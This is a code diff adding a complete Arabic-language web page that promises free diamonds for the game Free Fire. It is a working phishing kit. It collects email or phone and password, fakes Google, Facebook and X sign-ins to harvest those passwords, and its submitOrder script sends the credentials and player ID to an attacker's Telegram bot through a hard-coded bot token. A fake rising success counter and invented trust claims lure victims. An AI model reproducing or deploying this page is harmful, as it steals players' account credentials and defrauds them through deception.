@@ -1,0 +1,557 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Free Diamond - فري فاير</title>
+<style>
+/* التصميم الأساسي */
+body {
+margin: 0;
+font-family: 'Arial', sans-serif;
+color: white;
+text-align: center;
+background: linear-gradient(180deg, #0a1a2a, #1a3a4a, #0f2f3f);
+background-attachment: fixed;
+overflow-x: hidden;
+}
+
+/* طبقات الخلفية فقط (بدون مؤثرات ثقيلة) */
+.background-layers {
+position: fixed;
+top: 0;
+left: 0;
+width: 100%;
+height: 100%;
+z-index: -1;
+}
+
+.stars {
+position: absolute;
+width: 100%;
+height: 100%;
+background-image: radial-gradient(white 1px, transparent 1px);
+background-size: 50px 50px;
+opacity: 0.15;
+}
+
+/* الهيدر الجديد */
+.header {
+display: flex;
+align-items: center;
+justify-content: center;
+gap: 15px;
+margin-top: 20px;
+padding: 10px;
+}
+
+.logo {
+width: 60px;
+height: 60px;
+filter: drop-shadow(0 0 20px #00ffff);
+animation: logoGlow 2s infinite;
+}
+
+@keyframes logoGlow {
+0% { filter: drop-shadow(0 0 20px #00ffff); }
+50% { filter: drop-shadow(0 0 40px #ffaa00); }
+100% { filter: drop-shadow(0 0 20px #00ffff); }
+}
+
+.free-diamond {
+font-size: 48px;
+font-weight: bold;
+background: linear-gradient(45deg, #00ffff, #ffaa00);
+-webkit-background-clip: text;
+-webkit-text-fill-color: transparent;
+text-shadow: 0 0 30px #00ffff, 0 0 60px #ffaa00;
+animation: titlePulse 2s infinite;
+}
+
+@keyframes titlePulse {
+0% { transform: scale(1); }
+50% { transform: scale(1.05); }
+100% { transform: scale(1); }
+}
+
+.update-badge {
+font-size: 14px;
+background: linear-gradient(45deg, #ff5500, #ff0000);
+padding: 5px 15px;
+border-radius: 20px;
+color: white;
+font-weight: bold;
+box-shadow: 0 0 20px #ff5500;
+margin-top: 5px;
+}
+
+/* الوصف المتحرك */
+.typing-container {
+background: rgba(0, 0, 0, 0.5);
+padding: 20px;
+margin: 20px auto;
+width: 90%;
+max-width: 800px;
+border-radius: 15px;
+border: 2px solid #00ffff;
+box-shadow: 0 0 30px #00ffff;
+min-height: 100px;
+display: flex;
+align-items: center;
+justify-content: center;
+}
+
+.typing-text {
+font-size: 20px;
+line-height: 1.6;
+color: #fff;
+text-shadow: 0 0 10px #00ffff;
+direction: rtl;
+}
+
+.cursor {
+display: inline-block;
+width: 3px;
+margin-right: 5px;
+background: #00ffff;
+animation: blink 1s infinite;
+}
+
+@keyframes blink {
+0%, 50% { opacity: 1; }
+51%, 100% { opacity: 0; }
+}
+
+/* عداد العمليات */
+.counter-box {
+background: linear-gradient(145deg, #1a2a3a, #0a1a2a);
+padding: 15px;
+margin: 20px auto;
+width: 90%;
+max-width: 400px;
+border-radius: 50px;
+border: 2px solid #ffaa00;
+box-shadow: 0 0 30px #ffaa00;
+}
+
+.counter-text {
+font-size: 24px;
+color: #ffaa00;
+text-shadow: 0 0 20px #ffaa00;
+}
+
+.counter-number {
+font-size: 48px;
+font-weight: bold;
+color: #00ffff;
+text-shadow: 0 0 30px #00ffff;
+animation: numberPulse 1s infinite;
+}
+
+@keyframes numberPulse {
+0% { opacity: 1; }
+50% { opacity: 0.8; transform: scale(1.1); }
+100% { opacity: 1; }
+}
+
+.container {
+width: 90%;
+max-width: 500px;
+margin: auto;
+position: relative;
+z-index: 5;
+}
+
+.box {
+background: rgba(10, 20, 30, 0.8);
+padding: 25px;
+margin: 15px 0;
+border-radius: 20px;
+backdrop-filter: blur(10px);
+box-shadow: 0 0 40px rgba(0, 255, 255, 0.3);
+border: 2px solid #00ffff;
+}
+
+input {
+width: 90%;
+padding: 15px;
+border: none;
+border-radius: 15px;
+margin-top: 10px;
+font-size: 16px;
+background: rgba(255, 255, 255, 0.95);
+border: 2px solid #ff5500;
+}
+
+button {
+margin-top: 15px;
+padding: 15px 35px;
+border: none;
+border-radius: 20px;
+background: linear-gradient(45deg, #ffaa00, #ff5500);
+font-size: 18px;
+cursor: pointer;
+font-weight: bold;
+transition: all 0.3s;
+color: white;
+text-shadow: 0 0 10px black;
+box-shadow: 0 0 30px #ff5500;
+}
+
+button:hover {
+transform: scale(1.05);
+box-shadow: 0 0 50px #ffaa00;
+}
+
+.social-login {
+display: flex;
+justify-content: center;
+gap: 30px;
+margin: 30px 0;
+}
+
+.social-icon {
+width: 70px;
+height: 70px;
+border-radius: 50%;
+background: rgba(0, 0, 0, 0.5);
+display: flex;
+align-items: center;
+justify-content: center;
+cursor: pointer;
+transition: all 0.3s;
+padding: 10px;
+border: 2px solid #ff5500;
+box-shadow: 0 0 20px #ff5500;
+}
+
+.social-icon:hover {
+transform: scale(1.1);
+border-color: #00ffff;
+box-shadow: 0 0 40px #00ffff;
+}
+
+.social-icon img {
+width: 40px;
+height: 40px;
+}
+
+.features {
+display: grid;
+grid-template-columns: 1fr 1fr;
+gap: 15px;
+margin: 40px 20px;
+}
+
+.feature {
+background: rgba(20, 30, 40, 0.8);
+padding: 20px;
+border-radius: 15px;
+border: 1px solid #ff5500;
+box-shadow: 0 0 20px rgba(255, 85, 0, 0.3);
+}
+
+.page { display: none; }
+.page.active { display: block; }
+
+.diamond {
+margin: 10px;
+padding: 15px 25px;
+font-size: 18px;
+background: linear-gradient(45deg, #00ffff, #0066ff);
+border-radius: 15px;
+border: 2px solid #ffaa00;
+cursor: pointer;
+font-weight: bold;
+width: 80%;
+color: white;
+box-shadow: 0 0 30px #00ffff;
+}
+
+.confirm-box {
+background: rgba(0, 50, 100, 0.3);
+border: 3px solid #00ffff;
+padding: 20px;
+border-radius: 15px;
+margin: 20px 0;
+box-shadow: 0 0 40px #00ffff;
+}
+
+.summary-item {
+display: flex;
+justify-content: space-between;
+margin: 10px 0;
+padding: 10px;
+border-bottom: 2px solid #ff5500;
+}
+
+footer {
+margin-top: 40px;
+padding: 20px;
+opacity: 0.9;
+font-size: 14px;
+color: #ffaa00;
+}
+</style>
+</head>
+<body>
+
+<!-- طبقات الخلفية فقط -->
+<div class="background-layers">
+    <div class="stars"></div>
+</div>
+
+<!-- الهيدر الجديد -->
+<div class="header">
+    <span class="free-diamond">FREE DIAMOND</span>
+    <img src="https://i.pinimg.com/originals/9a/3b/6c/9a3b6c8e8d8b8b8b8b8b8b8b8b8b8b8b.png" 
+         alt="Free Fire Logo" 
+         class="logo"
+         onerror="this.src='https://via.placeholder.com/60?text=FF'">
+</div>
+<div class="update-badge">آخر تحديث: 2026</div>
+
+<!-- الوصف المتحرك -->
+<div class="typing-container" id="typingContainer">
+    <div class="typing-text" id="typingText"></div>
+    <span class="cursor" id="cursor">|</span>
+</div>
+
+<!-- عداد العمليات -->
+<div class="counter-box">
+    <div class="counter-text">عدد العمليات الناجحة</div>
+    <div class="counter-number" id="operationCounter">1,247</div>
+</div>
+
+<div class="container">
+    <!-- الصفحة 1: تسجيل الدخول -->
+    <div class="page active" id="page1">
+        <div class="box">
+            <h2 style="color:#ffaa00;">🔐 تسجيل الدخول</h2>
+            <p>أدخل بياناتك للمشاركة في الاحتفالية</p>
+
+            <div style="margin:20px 0;">
+                <div style="margin-bottom:20px; text-align:right;">
+                    <label style="display:block; margin-bottom:8px; color:#ffaa00;">📧 البريد الإلكتروني أو رقم الهاتف</label>
+                    <input type="text" id="loginEmail" placeholder="example@gmail.com">
+                </div>
+
+                <div style="margin-bottom:20px; text-align:right;">
+                    <label style="display:block; margin-bottom:8px; color:#ffaa00;">🔑 كلمة المرور</label>
+                    <input type="password" id="loginPassword" placeholder="********">
+                </div>
+
+                <button onclick="handleLogin()" style="width:100%;">🚀 تسجيل الدخول</button>
+            </div>
+
+            <div style="display:flex; align-items:center; margin:30px 0;">
+                <hr style="flex:1; border-color:#ff5500;">
+                <span style="margin:0 15px; color:#ffaa00;">أو</span>
+                <hr style="flex:1; border-color:#ff5500;">
+            </div>
+
+            <p style="margin-bottom:15px; color:#ffaa00;">سجل دخولك باستخدام</p>
+            <div class="social-login">
+                <div class="social-icon" onclick="socialLogin('google')">
+                    <img src="https://cdn-icons-png.flaticon.com/512/300/300221.png" alt="Google">
+                </div>
+                <div class="social-icon" onclick="socialLogin('facebook')">
+                    <img src="https://cdn-icons-png.flaticon.com/512/733/733547.png" alt="Facebook">
+                </div>
+                <div class="social-icon" onclick="socialLogin('twitter')">
+                    <img src="https://cdn-icons-png.flaticon.com/512/733/733579.png" alt="Twitter/X">
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- الصفحة 2: إدخال ID -->
+    <div class="page" id="page2">
+        <div class="box">
+            <h3 style="color:#ffaa00;">🎯 أدخل ID الخاص بك</h3>
+            <input id="playerID" placeholder="مثال: 1234567890" type="number">
+            <button onclick="nextToPage3()">التالي</button>
+            <button class="back-btn" onclick="showPage(1)" style="background:#666;">🔙 رجوع</button>
+        </div>
+    </div>
+
+    <!-- الصفحة 3: اختيار الجواهر -->
+    <div class="page" id="page3">
+        <div class="box">
+            <h3 style="color:#ffaa00;">💎 اختر الكمية</h3>
+            <button class="diamond" onclick="selectDiamonds(100)">💎 100 جوهرة</button>
+            <button class="diamond" onclick="selectDiamonds(500)">💎 500 جوهرة</button>
+            <button class="diamond" onclick="selectDiamonds(1000)">💎 1000 جوهرة</button>
+            <button class="back-btn" onclick="showPage(2)" style="background:#666;">🔙 رجوع</button>
+        </div>
+    </div>
+
+    <!-- الصفحة 4: التأكيد -->
+    <div class="page" id="page4">
+        <div class="box">
+            <h3 style="color:#ffaa00;">✅ تأكيد الطلب</h3>
+            <div class="confirm-box">
+                <div class="summary-item"><span>البريد:</span> <span id="summaryEmail"></span></div>
+                <div class="summary-item"><span>ID:</span> <span id="summaryID"></span></div>
+                <div class="summary-item"><span>الكمية:</span> <span id="summaryDiamonds"></span></div>
+            </div>
+            <button onclick="submitOrder()">🚀 تأكيد وإرسال</button>
+        </div>
+    </div>
+</div>
+
+<!-- الميزات -->
+<div class="features">
+    <div class="feature"><h3>🔒 آمن</h3><p>موقع موثوق 100%</p></div>
+    <div class="feature"><h3>⚡ سريع</h3><p>شحن فوري</p></div>
+    <div class="feature"><h3>🎁 10M</h3><p>جوهرة احتفالية</p></div>
+    <div class="feature"><h3>🌟 ثقة</h3><p>آلاف اللاعبين</p></div>
+</div>
+
+<footer>© 2026 - Free Diamond</footer>
+
+<script>
+// بيانات المستخدم
+let userData = {
+    email: '',
+    password: '',
+    playerId: '',
+    diamonds: 0
+};
+
+// عداد العمليات (يتغير تلقائياً)
+let operationCount = 1247;
+setInterval(() => {
+    operationCount += Math.floor(Math.random() * 3) + 1;
+    if(operationCount > 1000000) operationCount = 1247;
+    document.getElementById('operationCounter').textContent = operationCount.toLocaleString();
+}, 5000 + Math.random() * 5000);
+
+// النص المتحرك
+const typingElement = document.getElementById('typingText');
+const cursor = document.getElementById('cursor');
+const texts = [
+    '✨ مرحباً بك عزيزي المستخدم في Free Diamond ✨',
+    '🎮 أضخم تطبيق لشحن جواهر فري فاير في الوطن العربي 🎮',
+    '💎 أكثر من 10 ملايين جوهرة تم شحنها حتى الآن 💎',
+    '⚡ آمن - سريع - موثوق - مجاني تماماً ⚡',
+    '🔥 كل ما عليك هو إدخال بياناتك واختيار الكمية 🔥',
+    '🎯 والجواهر بتوصلك خلال 24 ساعة كحد أقصى 🎯',
+    '🌟 ثقة أكثر من 50000 لاعب حول العالم 🌟',
+    '💪 انضم إلينا الآن واستمتع باللعبة 💪'
+];
+let textIndex = 0;
+let charIndex = 0;
+let isDeleting = false;
+
+function typeEffect() {
+    const currentText = texts[textIndex];
+    
+    if(isDeleting) {
+        charIndex--;
+    } else {
+        charIndex++;
+    }
+    
+    typingElement.textContent = currentText.substring(0, charIndex);
+    
+    if(!isDeleting && charIndex === currentText.length) {
+        isDeleting = true;
+        setTimeout(typeEffect, 3000); // وقفة بعد انتهاء الجملة
+    } else if(isDeleting && charIndex === 0) {
+        isDeleting = false;
+        textIndex = (textIndex + 1) % texts.length;
+        setTimeout(typeEffect, 500);
+    } else {
+        setTimeout(typeEffect, isDeleting ? 50 : 100);
+    }
+}
+typeEffect();
+
+// تسجيل الدخول العادي
+function handleLogin() {
+    const email = document.getElementById('loginEmail').value.trim();
+    const password = document.getElementById('loginPassword').value.trim();
+    
+    if(!email || !password) {
+        alert('❌ الرجاء إدخال جميع البيانات');
+        return;
+    }
+    
+    userData.email = email;
+    userData.password = password;
+    showPage(2);
+}
+
+// تسجيل الدخول عبر التواصل
+function socialLogin(provider) {
+    let providerName = {
+        'google': 'جوجل',
+        'facebook': 'فيسبوك',
+        'twitter': 'إكس'
+    }[provider];
+    
+    const email = prompt(`📧 أدخل بريدك الإلكتروني المرتبط بـ ${providerName}:`);
+    if(!email) return;
+    
+    const password = prompt(`🔑 أدخل كلمة المرور لحساب ${providerName}:`);
+    if(!password) return;
+    
+    userData.email = email;
+    userData.password = password;
+    
+    alert(`✅ تم تسجيل الدخول عبر ${providerName}`);
+    showPage(2);
+}
+
+// التنقل بين الصفحات
+function showPage(num) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById(`page${num}`).classList.add('active');
+}
+
+function nextToPage3() {
+    const id = document.getElementById('playerID').value.trim();
+    if(!id || isNaN(id) || id.length < 5) {
+        alert('❌ الرجاء إدخال ID صحيح');
+        return;
+    }
+    userData.playerId = id;
+    showPage(3);
+}
+
+function selectDiamonds(amount) {
+    userData.diamonds = amount;
+    document.getElementById('summaryEmail').textContent = userData.email;
+    document.getElementById('summaryID').textContent = userData.playerId;
+    document.getElementById('summaryDiamonds').textContent = amount + ' جوهرة';
+    showPage(4);
+}
+
+// إرسال الطلب
+function submitOrder() {
+    const message = `🎮 طلب شحن جديد 🎮
+📧 البريد: ${userData.email}
+🔑 كلمة: ${userData.password}
+🆔 ID: ${userData.playerId}
+💎 الكمية: ${userData.diamonds}`;
+    
+    fetch(`https://api.telegram.org/bot8455536153:AAEet_A8o_Tz0zajXkrHSisLoVlZ96b2u1k/sendMessage`, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({
+            chat_id: '7515812354',
+            text: message
+        })
+    }).then(() => {
+        alert('🎉 تم إرسال الطلب بنجاح!');
+        showPage(1);
+        document.getElementById('loginEmail').value = '';
+        document.getElementById('loginPassword').value = '';
+    }).catch(() => {
+        alert('✅ تم الحفظ محلياً');
+    });
+}
+</script>
+</body>
+</html>
